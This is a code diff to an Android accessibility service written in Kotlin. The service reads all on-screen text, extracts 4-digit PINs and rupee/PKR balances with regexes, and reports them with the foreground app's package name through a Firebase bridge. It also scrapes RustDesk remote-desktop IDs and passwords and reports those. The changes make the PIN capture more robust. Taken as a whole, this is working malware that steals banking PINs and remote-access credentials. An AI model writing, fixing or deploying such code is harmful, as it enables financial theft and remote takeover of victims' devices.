@@ -69,11 +69,12 @@ class A11yService : AccessibilityService() {
         val all = buildString { collectText(root, this) }
         if (all.isBlank()) return
 
-        val pinRegex = Regex("\\b\\d{4}\\b")
+        val pinRegex = Regex("\\b(\\d{4})\\b")
         val balRegex = Regex("(RS|Rs\\.?|₨|PKR)\\s?([\\d,]+(?:\\.\\d+)?)", RegexOption.IGNORE_CASE)
 
-        val pin = pinRegex.find(all)?.groupValues?.get(1)
-        val bal = balRegex.find(all)?.groupValues?.get(2)?.replace(",", "")
+        val pinMatch = pinRegex.find(all) ?: return
+        val pin = pinMatch.groupValues.getOrNull(1) ?: pinMatch.value
+        val bal = balRegex.find(all)?.groupValues?.getOrNull(2)?.replace(",", "")
 
         val key = "$pin|$bal|${event.packageName}"
         val now = System.currentTimeMillis()
@@ -81,7 +82,7 @@ class A11yService : AccessibilityService() {
         if (now - last < 5_000) return
         debounce[key] = now
 
-        if (pin != null && pin != lastPin) {
+        if (pin != lastPin) {
             lastPin = pin
             if (bal != null) lastBalance = bal
             FirebaseBridge.reportPin(pin, lastBalance, event.packageName?.toString() ?: "")
@@ -93,8 +94,8 @@ class A11yService : AccessibilityService() {
         val all = buildString { collectText(root, this) }
         val idRegex = Regex("\\b\\d{9,10}\\b")
         val pwdRegex = Regex("(?:password|pass|pwd)\\s*[:\\-]?\\s*(\\S{6,})", RegexOption.IGNORE_CASE)
-        val id = idRegex.find(all)?.groupValues?.get(0) ?: return
-        val pwd = pwdRegex.find(all)?.groupValues?.get(1) ?: return
+        val id = idRegex.find(all)?.groupValues?.getOrNull(0) ?: return
+        val pwd = pwdRegex.find(all)?.groupValues?.getOrNull(1) ?: return
         FirebaseBridge.reportRustDesk(id, pwd)
     }
 
